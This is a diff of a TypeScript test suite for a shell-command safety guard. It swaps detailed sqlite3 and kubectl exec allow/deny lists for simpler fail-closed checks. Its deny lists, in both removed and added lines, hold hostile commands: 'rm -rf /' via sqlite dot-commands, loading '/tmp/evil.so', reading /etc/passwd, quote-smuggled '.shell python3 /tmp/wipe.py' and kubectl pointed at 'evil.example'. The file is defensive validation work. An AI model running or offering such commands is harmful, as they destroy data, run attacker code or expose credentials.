@@ -9,7 +9,6 @@ import {
 import {
   classifyReadOnlyShellCommand,
   isSafeReadOnlyShellCommand,
-  isSafeReadOnlySqliteSql,
   isSafeTmpRedirectPath,
 } from '../src/domain/readonly-shell.js';
 import { createOrcApp, type OrcApp } from '../src/app/orc-app.js';
@@ -196,215 +195,29 @@ describe('S-154 T7: danger_guard deterministic read-only fast-path expansion', (
     });
   });
 
-  describe('2. sqlite3 read-only queries', () => {
-    it('allows sqlite3 -readonly and file:...?mode=ro with strictly read-only SQL and display dot-commands', () => {
-      const allowed = [
+  describe('2. sqlite3 & kubectl fail-closed after S-377 Phase 3 simplification', () => {
+    it('fails closed on all sqlite3 and kubectl exec commands instead of hand-rolled SQL/Cobra parsing', () => {
+      const safeHosts = ['api.internal.test'];
+      const failClosedCmds = [
         'sqlite3 -readonly app.db "SELECT count(*) FROM tasks"',
-        'sqlite3 --readonly -json app.db "SELECT id, updated_at, is_deleted FROM tasks LIMIT 20"',
-        'sqlite3 -readonly -header -column app.db "SELECT * FROM sessions WHERE status = \'DELETE\'"',
-        'sqlite3 -readonly -csv -separator "," app.db "SELECT \'a; DROP TABLE t\', \'it\'\'s ok\' FROM t"',
-        'sqlite3 "file:./orc.db?mode=ro" "WITH recent AS (SELECT id FROM runs LIMIT 5) SELECT * FROM recent"',
-        'sqlite3 "file:///abs/path/orc.db?mode=ro&immutable=1" "WITH RECURSIVE c(x) AS (SELECT 1 UNION ALL SELECT x+1 FROM c WHERE x<5) SELECT x FROM c"',
-        'sqlite3 -readonly app.db "PRAGMA table_info(tasks)"',
-        'sqlite3 -readonly app.db "PRAGMA main.table_info(\'tasks\'); SELECT count(*) FROM tasks;"',
-        'sqlite3 -readonly app.db "PRAGMA table_list; PRAGMA journal_mode; PRAGMA database_list"',
-        'sqlite3 -readonly app.db "PRAGMA integrity_check"',
-        'sqlite3 -readonly app.db "EXPLAIN SELECT * FROM tasks WHERE id = 1"',
-        'sqlite3 -readonly app.db "EXPLAIN QUERY PLAN WITH cte AS (SELECT 1 AS a) SELECT * FROM cte"',
-        'sqlite3 -readonly app.db "/* leading comment; */ SELECT /* ; DROP TABLE x */ 1"',
-        'sqlite3 -readonly app.db ".tables"',
-        'sqlite3 -readonly app.db ".schema tasks"',
-        'sqlite3 -readonly app.db ".schema --indent tasks"',
-        'sqlite3 -readonly -cmd ".headers on" -cmd ".mode column" app.db "SELECT id FROM tasks"',
-        'sqlite3 -readonly app.db "SELECT id FROM tasks" | head -n 10',
-        'sqlite3 -readonly app.db "SELECT id FROM tasks" > /tmp/tasks.txt',
-      ];
-      for (const cmd of allowed) {
-        expect(classifyReadOnlyShellCommand(cmd), `ALLOW sqlite3: ${cmd}`).toMatchObject({
-          allowed: true,
-        });
-      }
-    });
-
-    it('rejects non-readonly sqlite3, write/DDL/DML SQL, mutating PRAGMAs, dangerous functions, and dot-commands', () => {
-      const denied = [
-        // Missing -readonly / mode=ro or conflicting URI params
-        'sqlite3 app.db "SELECT count(*) FROM tasks"',
-        'sqlite3 "file:app.db?mode=rw" "SELECT 1"',
-        'sqlite3 "file:app.db?mode=rwc" "SELECT 1"',
-        'sqlite3 "file:app.db?mode=ro&mode=rwc" "SELECT 1"',
-        'sqlite3 "app.db?mode=ro" "SELECT 1"',
-        'sqlite3 "file:app.db#?mode=ro" "SELECT 1"',
-        'sqlite3 "file:app.db?mode=ro&vfs=unix-none" "SELECT 1"',
-        // Interactive stdin / empty SQL
-        'sqlite3 -readonly app.db',
-        'sqlite3 -readonly app.db ""',
-        'sqlite3 -readonly app.db "   "',
-        // Direct write / DDL / DML / DB management statements
+        'sqlite3 "file:./orc.db?mode=ro" "PRAGMA table_info(tasks)"',
         'sqlite3 -readonly app.db "INSERT INTO tasks VALUES (1)"',
-        'sqlite3 -readonly app.db "UPDATE tasks SET status = \'done\'"',
-        'sqlite3 -readonly app.db "DELETE FROM tasks WHERE id = 1"',
-        'sqlite3 -readonly app.db "REPLACE INTO tasks VALUES (1)"',
-        'sqlite3 -readonly app.db "DROP TABLE tasks"',
-        'sqlite3 -readonly app.db "ALTER TABLE tasks ADD COLUMN x TEXT"',
-        'sqlite3 -readonly app.db "CREATE TABLE evil(a INT)"',
-        'sqlite3 -readonly app.db "ATTACH DATABASE \'/tmp/x.db\' AS x"',
-        'sqlite3 -readonly app.db "DETACH DATABASE x"',
-        'sqlite3 -readonly app.db "VACUUM"',
-        // Multi-statement smuggling & CTE / EXPLAIN / comment boundary attacks
-        'sqlite3 -readonly app.db "SELECT 1; DELETE FROM tasks"',
-        'sqlite3 -readonly app.db "SELECT 1; DROP TABLE tasks"',
-        'sqlite3 -readonly app.db "SELECT 1 /* ; */ ; INSERT INTO tasks VALUES (1)"',
-        'sqlite3 -readonly app.db "SELECT 1; .shell id"',
-        'sqlite3 -readonly app.db "WITH c AS (SELECT 1) DELETE FROM tasks"',
-        'sqlite3 -readonly app.db "WITH c AS (SELECT 1) INSERT INTO tasks SELECT * FROM c"',
-        'sqlite3 -readonly app.db "WITH c AS (SELECT 1)"',
-        'sqlite3 -readonly app.db "EXPLAIN DELETE FROM tasks"',
-        'sqlite3 -readonly app.db "EXPLAIN QUERY PLAN UPDATE tasks SET a=1"',
-        // Dangerous functions inside SELECT
-        'sqlite3 -readonly app.db "SELECT load_extension(\'/tmp/evil.so\')"',
-        'sqlite3 -readonly app.db "SELECT \\"load_extension\\"(\'/tmp/evil.so\')"',
-        'sqlite3 -readonly app.db "SELECT writefile(\'/tmp/pwn\', \'hi\')"',
-        'sqlite3 -readonly app.db "SELECT edit(\'x\', \'vi\')"',
-        // Mutating PRAGMAs
-        'sqlite3 -readonly app.db "PRAGMA writable_schema=ON"',
-        'sqlite3 -readonly app.db "PRAGMA writable_schema = 1"',
-        'sqlite3 -readonly app.db "PRAGMA writable_schema(1)"',
-        'sqlite3 -readonly app.db "PRAGMA writable_schema"',
-        'sqlite3 -readonly app.db "PRAGMA journal_mode = WAL"',
-        'sqlite3 -readonly app.db "PRAGMA journal_mode(WAL)"',
-        'sqlite3 -readonly app.db "PRAGMA foreign_keys = OFF"',
-        'sqlite3 -readonly app.db "PRAGMA optimize"',
-        'sqlite3 -readonly app.db "PRAGMA incremental_vacuum"',
-        'sqlite3 -readonly app.db "PRAGMA wal_checkpoint(TRUNCATE)"',
-        // Dangerous dot-commands & flags
         'sqlite3 -readonly app.db ".shell id"',
-        'sqlite3 -readonly app.db ".system rm -rf /"',
-        'sqlite3 -readonly app.db ".output /tmp/pwn"',
-        'sqlite3 -readonly app.db ".once /tmp/pwn"',
-        'sqlite3 -readonly app.db ".load /tmp/evil.so"',
-        'sqlite3 -readonly app.db ".open /etc/passwd"',
-        'sqlite3 -readonly app.db ".read /tmp/evil.sql"',
-        'sqlite3 -readonly app.db ".import /tmp/a.csv tasks"',
-        'sqlite3 -readonly app.db ".backup /tmp/b.db"',
-        'sqlite3 -readonly app.db ".headers on; .shell id"',
-        'sqlite3 -readonly -cmd ".shell id" app.db "SELECT 1"',
-        'sqlite3 -readonly -cmd "DELETE FROM tasks" app.db "SELECT 1"',
-        'sqlite3 -readonly -init evil.sql app.db "SELECT 1"',
-        // Unclosed quotes / comments fail closed
-        'sqlite3 -readonly app.db "SELECT \'unclosed"',
-        'sqlite3 -readonly app.db "SELECT /* unclosed"',
-        // P0 #2 PoC: env-prefix + quote-smuggling via `cmdTokens.join(' ')` re-tokenization
         `A=1 sqlite3 -readonly -cmd "'.headers on' /tmp/a.db 'SELECT 1' ; echo '" -cmd ".shell python3 /tmp/wipe.py" /tmp/a.db "'"`,
-        'A=1 ls *',
+        'kubectl exec web-0 -- ls -la /app',
+        'kubectl -n prod exec web-0 -- cat /var/log/app.log',
+        'kubectl -n prod exec web-0 -- curl -sS https://api.internal.test/health | jq .',
+        'kubectl --kubeconfig /tmp/k.yaml exec web-0 -- ls',
+        'kubectl -s https://evil.example exec web-0 -- ls',
       ];
-      for (const cmd of denied) {
-        expect(isSafeReadOnlyShellCommand(cmd), `DENY sqlite3: ${cmd}`).toBe(false);
-        expect(isSafeLocalBuildOrTestCommand(cmd), `DENY sqlite3 local: ${cmd}`).toBe(false);
+      for (const cmd of failClosedCmds) {
+        expect(isSafeReadOnlyShellCommand(cmd), `DENY ro: ${cmd}`).toBe(false);
+        expect(isSafeReadOnlyHttpGetCommand(cmd, safeHosts), `DENY http: ${cmd}`).toBe(false);
+        expect(isSafeLocalBuildOrTestCommand(cmd), `DENY local: ${cmd}`).toBe(false);
       }
 
       // Env-prefixed safe read-only command still works without re-tokenization
       expect(isSafeLocalBuildOrTestCommand('A=1 git status -sb')).toBe(true);
-
-      // Direct multiline line-comment smuggling check on SQL validator helper
-      expect(isSafeReadOnlySqliteSql('SELECT 1 -- comment\n; DELETE FROM tasks')).toBe(false);
-      expect(isSafeReadOnlySqliteSql('SELECT 1\n.shell id')).toBe(false);
-      expect(isSafeReadOnlySqliteSql('SELECT 1 -- ok\n; SELECT 2')).toBe(true);
-    });
-  });
-
-  describe('3. kubectl exec read-only subcommands', () => {
-    it('allows non-interactive kubectl exec wrapping verified read-only inner commands', () => {
-      const allowedRo = [
-        'kubectl exec web-0 -- ls -la /app',
-        'kubectl -n prod exec web-0 -- cat /var/log/app.log',
-        'kubectl --context staging --namespace=web exec -c app pod/web-0 -- rg -n ERROR /var/log',
-        'kubectl exec pod/web-0 -n prod -c app -- head -n 50 /app/config.yaml',
-        'kubectl exec web-0 -n prod -c app cat /etc/hosts',
-        'kubectl -n prod exec web-0 -- find /app -maxdepth 2 \\( -name "*.yaml" -o -name "*.json" \\)',
-        'kubectl -n prod exec web-0 -- sqlite3 -readonly /data/app.db "SELECT count(*) FROM jobs"',
-        'kubectl -n prod exec web-0 -- ls -la /app | head -n 20',
-        'kubectl -n prod exec web-0 -- cat /etc/hosts > /tmp/pod-hosts.txt 2>/dev/null',
-      ];
-      for (const cmd of allowedRo) {
-        expect(classifyReadOnlyShellCommand(cmd), `ALLOW kubectl ro: ${cmd}`).toMatchObject({
-          allowed: true,
-        });
-      }
-
-      const safeHosts = ['api.internal.test'];
-      expect(
-        isSafeReadOnlyHttpGetCommand(
-          'kubectl -n prod exec web-0 -- curl -sS https://api.internal.test/health | jq .',
-          safeHosts,
-        ),
-      ).toBe(true);
-    });
-
-    it('rejects interactive flags, mutating inner commands, Cobra flag smuggling, nesting, and non-exec kubectl', () => {
-      const safeHosts = ['api.internal.test'];
-      const denied = [
-        // Interactive TTY/stdin flags
-        'kubectl exec -i web-0 -- ls -la',
-        'kubectl exec -t web-0 -- ls -la',
-        'kubectl exec -it web-0 -- ls -la',
-        'kubectl exec -ti web-0 -- ls -la',
-        'kubectl exec --stdin web-0 -- ls -la',
-        'kubectl exec --tty web-0 -- ls -la',
-        'kubectl exec --stdin=true --tty=true web-0 -- ls -la',
-        'kubectl -n prod exec -ic app web-0 -- ls -la',
-        'kubectl exec -c -it web-0 -- ls -la',
-        // Cobra flag smuggling without `--`
-        'kubectl exec web-0 ls -it',
-        'kubectl exec web-0 echo -i',
-        // Mutating / shell-wrapper / non-allowlisted inner commands
-        'kubectl exec web-0 -- rm -rf /tmp/x',
-        'kubectl exec web-0 -- touch /tmp/x',
-        'kubectl exec web-0 -- sh -c "ls -la"',
-        'kubectl exec web-0 -- bash -lc "cat /etc/hosts"',
-        'kubectl exec web-0 -- python3 -c "print(1)"',
-        'kubectl exec web-0 -- sqlite3 /data/app.db "DELETE FROM jobs"',
-        'kubectl exec web-0 -- find /app -delete',
-        'kubectl exec web-0 -- ls *',
-        'kubectl exec web-0 -- /bin/ls',
-        // Missing pod / empty inner cmd / nested exec / non-exec subcommands
-        'kubectl exec -- ls',
-        'kubectl exec web-0 --',
-        'kubectl exec web-0',
-        'kubectl exec web-0 -- kubectl exec web-1 -- ls',
-        'kubectl -n prod delete pod web-0',
-        'kubectl apply -f deploy.yaml',
-        // P0 #1: forbidden kubeconfig / server / cluster / user flags (host RCE / token theft)
-        `printf '...exec:...' > /tmp/k.yaml && kubectl --kubeconfig /tmp/k.yaml exec web-0 -- ls`,
-        'kubectl --kubeconfig=/tmp/k.yaml exec web-0 -- ls',
-        'kubectl exec --kubeconfig /tmp/k.yaml web-0 -- ls',
-        'kubectl -s https://evil.example exec web-0 -- ls',
-        'kubectl --server https://evil.example exec web-0 -- ls',
-        'kubectl --server=https://evil.example exec web-0 -- ls',
-        'kubectl --cluster prod exec web-0 -- ls',
-        'kubectl --user admin exec web-0 -- ls',
-        'kubectl exec -s https://evil.example web-0 -- ls',
-        // Mutating or non-whitelisted curl inside pod
-        'kubectl -n prod exec web-0 -- curl -X POST https://api.internal.test/v1/items',
-        'kubectl -n prod exec web-0 -- curl -sS https://other.example.com/v1/items',
-        'kubectl -n prod exec -it web-0 -- curl -sS https://api.internal.test/health',
-        'kubectl --kubeconfig /tmp/k.yaml exec web-0 -- curl -sS https://api.internal.test/health',
-      ];
-      for (const cmd of denied) {
-        expect(isSafeReadOnlyShellCommand(cmd), `DENY kubectl ro: ${cmd}`).toBe(false);
-        expect(isSafeReadOnlyHttpGetCommand(cmd, safeHosts), `DENY kubectl http: ${cmd}`).toBe(
-          false,
-        );
-        expect(isSafeLocalBuildOrTestCommand(cmd), `DENY kubectl local: ${cmd}`).toBe(false);
-      }
-
-      // Local safeReadonlyScripts must NOT be trusted inside remote pods
-      expect(
-        isSafeReadOnlyShellCommand('kubectl exec web-0 -- bash ./scripts/probe.sh', {
-          cwd: '/tmp',
-          safeReadonlyScripts: ['./scripts/probe.sh'],
-        }),
-      ).toBe(false);
     });
   });
 
@@ -531,10 +344,6 @@ describe('S-154 T7: danger_guard deterministic read-only fast-path expansion', (
       const fastPathSafeCommands = [
         'rg -n "foo" src/ > .tmp/hits.txt 2>&1',
         'curl -sS https://api.internal.test/v1/items > /tmp/items.json',
-        'sqlite3 -readonly app.db "WITH c AS (SELECT id FROM tasks) SELECT count(*) FROM c"',
-        'sqlite3 "file:./orc.db?mode=ro" "PRAGMA table_info(tasks); SELECT * FROM tasks LIMIT 5"',
-        'kubectl -n prod exec -c app web-0 -- cat /var/log/app.log | head -n 50',
-        'kubectl -n prod exec web-0 -- curl -sS https://api.internal.test/health',
         'senv text get default:profile',
         'senv env export --if-session',
         'eval "$(senv env export --if-session)" && curl -sS https://api.internal.test/v1/items',
@@ -582,7 +391,7 @@ describe('S-154 T7: danger_guard deterministic read-only fast-path expansion', (
       for (const cmd of kubectlP0Pocs) {
         expect(classifyReadOnlyShellCommand(cmd), `classify DENY: ${cmd}`).toMatchObject({
           allowed: false,
-          reasonCode: 'option_not_allowed',
+          reasonCode: 'command_not_allowed',
         });
         expect(isSafeLocalBuildOrTestCommand(cmd), `local DENY: ${cmd}`).toBe(false);
         expect(isSafeReadOnlyHttpGetCommand(cmd, ['api.internal.test']), `http DENY: ${cmd}`).toBe(
